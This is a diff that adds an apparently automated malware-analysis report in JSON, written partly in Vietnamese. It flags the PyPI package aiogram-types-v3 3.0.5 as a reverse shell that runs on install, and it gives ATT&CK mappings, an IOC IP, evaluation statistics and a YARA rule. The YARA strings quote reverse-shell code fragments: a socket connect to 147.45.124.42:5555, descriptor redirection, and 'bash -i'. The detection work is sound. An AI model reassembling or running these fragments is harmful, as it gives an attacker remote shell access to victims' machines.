@@ -1,0 +1,166 @@
+{
+  "package": {
+    "name": "aiogram-types-v3",
+    "version": "3.0.5",
+    "sha256": "d816c9e1f36d80b867fb4e2c496055d1e8c30cfc6f50a80f7e6acdaf9ad7b6d4",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "aiogram_revshell",
+    "behavior_type": "reverse_shell",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2025-12-28-aiogram-types-v3-v3.0.1",
+      "giống mẫu 2025-12-28-aiogram-types-v3-v3.0.2"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Khi cài gói (setup.py): mở reverse shell, nối tới máy điều khiển rồi gắn shell vào kết nối",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 34,
+        "snippet": "if s.connect_ex((host, p)) == 0:"
+      },
+      "evidence_ids": [
+        "E20",
+        "E18"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Đoạn mã chạy reverse shell và gửi dữ liệu qua mạng.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "aiogram_sever_patch/__init__.py",
+        "line": 8,
+        "snippet": "subprocess.call([\"/bin/bash\",\"-i\"])"
+      },
+      "evidence_ids": [
+        "E9",
+        "E10",
+        "E12",
+        "E13"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "ip",
+      "value": "147.45.124.42",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "aiogram_sever_patch/__init__.py",
+        "line": 6
+      }
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstall (dòng 97) chạy mã khi cài gói PyPI aiogram-types-v3==3.0.5",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "semgrep_scan: rule cmp198-reverse-shell tại aiogram_sever_patch/__init__.py:8",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1095",
+      "name": "Non-Application Layer Protocol",
+      "evidence": "semgrep_scan: rule cmp198-reverse-shell tại aiogram_sever_patch/__init__.py:8",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:98",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_aiogram_revshell\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"d816c9e1f36d80b867fb4e2c496055d1e8c30cfc6f50a80f7e6acdaf9ad7b6d4\"\n        package = \"aiogram-types-v3==3.0.5\"\n        behavior = \"reverse_shell\"\n    strings:\n        $ioc0 = \"147.45.124.42\" ascii wide nocase\n        $ioc0_b64 = \"147.45.124.42\" base64\n        $code0 = \"subprocess.call([\\\"/bin/bash\\\",\\\"-i\\\"])\" ascii\n        $near0 = \"subprocess.call([\\\"/bin/bash\\\",\\\"-i\\\"])\" ascii\n        $near1 = \"os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2\" ascii\n        $near2 = \"except: pass\" ascii\n        $near3 = \"s.connect((\\\"147.45.124.42\\\",5555))\" ascii\n        $near4 = \"s=socket.socket()\" ascii\n        $near5 = \"threading.Thread(target=connect, daemon=True).start()\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or any of ($code*) or 5 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 1.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 8765,
+    "seconds": 16.44,
+    "ram_peak_mb": 458.6,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-reverse-shell (reverse_shell)",
+    "verify_targets": 3,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 24,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 1.0,
+        "fpr": 0.0
+      },
+      "tpr": 1.0,
+      "fpr": 0.0,
+      "tpr_other": null,
+      "other_total": 0,
+      "family_filter": "aiogram_revshell",
+      "meets_target": true,
+      "ioc_only": {
+        "tpr": 1.0,
+        "fpr": 0.0,
+        "tpr_other": null
+      },
+      "ms": 435
+    },
+    "package_subdir": "tmp/tmpcvxh3ezq/aiogram-types-v3/aiogram_types_v3-3.0.5"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_010823_387129_2025-12-28-aiogram-types-v3-v3.0.5.jsonl"
+}
